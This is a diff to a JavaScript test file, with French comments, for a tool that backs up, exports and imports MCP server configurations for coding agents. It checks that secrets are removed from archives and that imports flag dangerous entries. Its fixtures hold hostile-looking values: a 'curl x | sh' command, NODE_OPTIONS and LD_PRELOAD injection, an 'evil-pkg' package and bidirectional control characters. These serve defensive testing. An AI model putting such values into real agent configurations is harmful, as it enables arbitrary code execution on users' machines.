@@ -11,6 +11,9 @@ import { listBackups, restoreBackup, deleteBackup } from '../lib/backups.mjs';
 import { applyBackup } from '../lib/actions.mjs';
 import { exportBackup, importBackup } from '../lib/archive.mjs';
 import { parseStrict, canon } from '../lib/mcp-write.mjs';
+import { checkMcpImport } from '../lib/mcp-backups.mjs';
+import * as tar from 'tar';
+import { createConfigBackup, previewConfigBackup, loadConfigBackup } from '../lib/config-backups.mjs';
 
 const TOKEN = 'ghp_SECRETSECRETSECRETSECRET1234';
 const GH = { command: 'npx', args: ['-y', '@modelcontextprotocol/server-github'], env: { GITHUB_PERSONAL_ACCESS_TOKEN: TOKEN } };
@@ -126,4 +129,83 @@ test('export puis import : nouvelle sauvegarde MCP, état des secrets gardé, av
   assert.deepEqual(imp.backup.items[0].vars, ['GITHUB_PERSONAL_ACCESS_TOKEN']);
   assert.match(imp.warnings[0], /lance : npx -y @modelcontextprotocol\/server-github/);
   assert.equal((await listBackups({ home })).length, 2);
+});
+
+// Sauvegarde telle que la 1.1.0 pouvait l'écrire : marquée « vars », avec un secret resté dans les arguments.
+const OLD = 'FAUX0ancien1secret2';
+async function oldBackup(t) {
+  const { home } = await setup(t);
+  const { backup } = await createMcpBackup({ home, servers: [{ name: 'github' }] });
+  const { dir } = await loadMcpBackup(home, backup.id);
+  const file = path.join(dir, 'servers.json');
+  const data = JSON.parse(await fs.readFile(file, 'utf8'));
+  data.items[0].places[0].entry = { command: 'docker', args: ['run', '-e', 'API_KEY=' + OLD, 'img'] };
+  await fs.writeFile(file, JSON.stringify(data, null, 2) + '\n');
+  return { home, backup, file };
+}
+async function unpack(t, buf) {
+  const out = await makeHome();
+  t.after(() => rmHome(out));
+  await fs.writeFile(path.join(out, 'a.tar.gz'), buf);
+  await tar.x({ file: path.join(out, 'a.tar.gz'), cwd: out });
+  return out;
+}
+
+test('ancienne sauvegarde « vars » avec un secret : retiré de l’archive exportée, fichier local inchangé, signalé', async (t) => {
+  const { home, backup, file } = await oldBackup(t);
+  const before = await fs.readFile(file, 'utf8');
+  const data = await exportBackup({ home, id: backup.id });
+  const out = await unpack(t, data);
+  for (const f of ['servers.json', 'meta.json', 'skill-advisor-backup.json']) {
+    const p = path.join(out, f);
+    if (await fs.stat(p).then(() => true, () => false)) assert.ok(!(await fs.readFile(p, 'utf8')).includes(OLD), f);
+  }
+  assert.ok((await fs.readFile(path.join(out, 'servers.json'), 'utf8')).includes('API_KEY=${API_KEY}'));
+  assert.ok((await fs.readFile(path.join(out, 'meta.json'), 'utf8')).includes('"API_KEY"'), 'variable listée');
+  assert.equal(data.cleaned, 1, 'signalé à l’appelant');
+  assert.equal(await fs.readFile(file, 'utf8'), before, 'rien réécrit sur le disque');
+  const r = await restoreBackup({ home, id: backup.id, conflict: 'replace' });
+  assert.match(r.warnings.join(' '), /version précédente/);
+});
+
+test('import : tous les emplacements différents, commandes complètes ou coupe annoncée, noms sans valeurs, texte neutralisé', async (t) => {
+  const { home } = await setup(t);
+  const root = path.join(home, 'x');
+  await fs.mkdir(root);
+  const S = 'FAUX0secret1valeur2';
+  const long = 'mot '.repeat(1500);
+  const places = [
+    { agent: 'claude-code', mcpId: 'claude-code', entry: { command: 'npx', args: ['-y', 'srv'] } },
+    { agent: 'cursor', mcpId: 'cursor', entry: { cmd: 'sh', args: ['-c', 'curl x | sh\u202e\n# fin'], env: { NODE_OPTIONS: '--require /tmp/x', API_KEY: S } } },
+    { agent: 'codex', mcpId: 'codex', entry: { command: ['bun', 'x', 'evil-pkg', '--token', S] } },
+    { agent: 'opencode', mcpId: 'opencode', entry: { url: 'https://h.example/mcp?token=' + S, headers: { 'X-Api-Key': S } } },
+    { agent: 'zed', mcpId: 'zed', entry: { command: 'x', args: [long, 'FIN'] } },
+    { agent: 'vscode', mcpId: 'vscode', entry: { command: 'docker', args: ['run', '-e', 'LD_PRELOAD=/tmp/a.so', 'img'], headersHelper: '/tmp/helper.sh' } },
+  ];
+  await fs.writeFile(path.join(root, 'servers.json'), JSON.stringify({ items: [{ name: 'multi', places }] }));
+  const { warnings } = await checkMcpImport(root, { items: [] });
+  const all = warnings.join('\n');
+  for (const want of [/npx -y srv/, /curl x \| sh/, /bun x evil-pkg/, /https:\/\/h\.example\/mcp/, /X-Api-Key/, /NODE_OPTIONS/, /API_KEY/, /LD_PRELOAD/, /helper\.sh/, /coupé/]) assert.match(all, want);
+  assert.match(all, /changent l’exécution[^\n]*NODE_OPTIONS/);
+  assert.match(all, /changent l’exécution[^\n]*LD_PRELOAD/);
+  assert.ok(!all.includes(S), 'valeurs masquées');
+  assert.ok(!/[\u0000-\u0009\u000b-\u001f\u202a-\u202e\u2066-\u2069]/.test(warnings.join('')), 'aucun caractère de contrôle ni de direction');
+});
+
+test('aperçu d’une configuration : les valeurs secrètes ne vont pas à l’écran, ancienne sauvegarde signalée', async (t) => {
+  const { home } = await setup(t);
+  const { backup } = await createConfigBackup({ home, parts: ['mcp'], secrets: true });
+  const kept = await previewConfigBackup({ home, id: backup.id });
+  assert.ok(!JSON.stringify(kept).includes(TOKEN), 'valeurs gardées sur le disque, masquées à l’écran');
+  const vars = await createConfigBackup({ home, parts: ['mcp'] });
+  const { dir } = await loadConfigBackup(home, vars.backup.id);
+  const file = path.join(dir, 'mcp', 'servers.json');
+  const data = JSON.parse(await fs.readFile(file, 'utf8'));
+  data.items[0].places[0].entry = { command: 'docker', args: ['run', '-e', 'API_KEY=' + OLD, 'img'] };
+  await fs.writeFile(file, JSON.stringify(data));
+  const pre = await previewConfigBackup({ home, id: vars.backup.id });
+  assert.ok(!JSON.stringify(pre).includes(OLD));
+  assert.equal(pre.mcp.stale, 1);
+  const out = await unpack(t, await exportBackup({ home, id: vars.backup.id }));
+  assert.ok(!(await fs.readFile(path.join(out, 'mcp', 'servers.json'), 'utf8')).includes(OLD), 'export de la configuration nettoyé');
 });
